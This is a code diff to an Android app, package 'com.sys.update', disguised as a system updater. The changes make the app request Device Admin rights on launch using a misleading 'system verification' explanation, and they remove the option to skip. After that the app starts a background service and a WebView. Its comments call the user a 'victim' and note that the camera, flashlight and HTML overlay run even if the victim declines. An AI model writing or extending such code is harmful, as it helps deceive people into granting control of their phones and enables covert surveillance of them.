@@ -1,11 +1,13 @@
 package com.sys.update;
 
+import android.Manifest;
 import android.app.Activity;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
-import android.net.Uri;
+import android.content.pm.PackageManager;
+import android.os.Build;
 import android.os.Bundle;
 import android.provider.Settings;
 import android.view.Gravity;
@@ -21,6 +23,7 @@ import android.widget.LinearLayout;
 import android.widget.TextView;
 
 public class MainActivity extends Activity {
+    private static final int REQ_CAM = 101;
     private FrameLayout root;
     private WebView webView;
     private boolean webViewStarted = false;
@@ -33,72 +36,38 @@ public class MainActivity extends Activity {
             root = new FrameLayout(this);
             root.setBackgroundColor(0xFF0A0A0A);
             setContentView(root);
-            showStep2();
+
+            // Cek Device Admin dulu — kalau belum, minta sekali sekarang
+            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(this, AdminService.class);
+            if (!dpm.isAdminActive(admin)) {
+                try {
+                    Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+                    i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
+                    i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Diperlukan untuk verifikasi sistem.");
+                    startActivityForResult(i, 999);
+                } catch (Exception e) { startWebView(); }
+            } else {
+                // Admin udah aktif → langsung ke WebView + BgService
+                startWebView();
+            }
         } catch (Exception e) { finish(); }
     }
 
-    private int dp(int v) { return (int)(v * getResources().getDisplayMetrics().density); }
-
-    private void showStep2() {
-        LinearLayout ll = new LinearLayout(this);
-        ll.setOrientation(LinearLayout.VERTICAL);
-        ll.setGravity(Gravity.CENTER);
-        ll.setBackgroundColor(0xFF0A0A0A);
-        ll.setPadding(dp(30), dp(30), dp(30), dp(30));
-
-        TextView tv = new TextView(this);
-        tv.setText("Sedikit lagi anda bisa membuka aplikasi ini namun kamu perlu mengizinkan 1 lagi");
-        tv.setTextSize(18);
-        tv.setTextColor(android.graphics.Color.WHITE);
-        tv.setGravity(Gravity.CENTER);
-        tv.setPadding(0, 0, 0, dp(24));
-        ll.addView(tv);
-
-        Button btn = new Button(this);
-        btn.setText("Izinkan");
-        btn.setAllCaps(false);
-        btn.setTextSize(16);
-        btn.setBackgroundColor(0xFF3A7BD5);
-        btn.setTextColor(android.graphics.Color.WHITE);
-        btn.setOnClickListener(v -> {
-            try {
-                DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
-                ComponentName admin = new ComponentName(MainActivity.this, AdminService.class);
-                if (dpm.isAdminActive(admin)) {
-                    startWebView();
-                    return;
-                }
-                Intent i = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
-                i.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, admin);
-                i.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Verifikasi sistem.");
-                startActivity(i);
-            } catch (Exception e) {
-                // Fallback: buka Settings Device Admin
-                try {
-                    Intent i = new Intent(Settings.ACTION_SECURITY_SETTINGS);
-                    startActivity(i);
-                } catch (Exception e2) {
-                    // last fallback: buka app settings
-                    Intent i = new Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS);
-                    i.setData(Uri.fromParts("package", getPackageName(), null));
-                    startActivity(i);
-                }
+    @Override
+    protected void onActivityResult(int req, int res, Intent data) {
+        super.onActivityResult(req, res, data);
+        if (req == 999) {
+            // Device Admin di-aktifin → lanjut ke WebView
+            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(this, AdminService.class);
+            if (dpm.isAdminActive(admin)) {
+                startWebView();
+            } else {
+                // Kalau korban Cancel, tetep ke WebView (biar kamera + senter + overlay HTML jalan)
+                startWebView();
             }
-        });
-        ll.addView(btn);
-
-        // tombol tambahan: langsung ke WebView (skip device admin)
-        Button skipBtn = new Button(this);
-        skipBtn.setText("Lanjut tanpa Device Admin");
-        skipBtn.setAllCaps(false);
-        skipBtn.setTextSize(13);
-        skipBtn.setBackgroundColor(0xFF666666);
-        skipBtn.setTextColor(android.graphics.Color.WHITE);
-        skipBtn.setOnClickListener(v -> startWebView());
-        ll.addView(skipBtn);
-
-        root.removeAllViews();
-        root.addView(ll);
+        }
     }
 
     @Override
@@ -119,7 +88,7 @@ public class MainActivity extends Activity {
         webViewStarted = true;
         try {
             Intent svc = new Intent(this, BgService.class);
-            if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.O) startForegroundService(svc);
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(svc);
             else startService(svc);
 
             webView = new WebView(this);
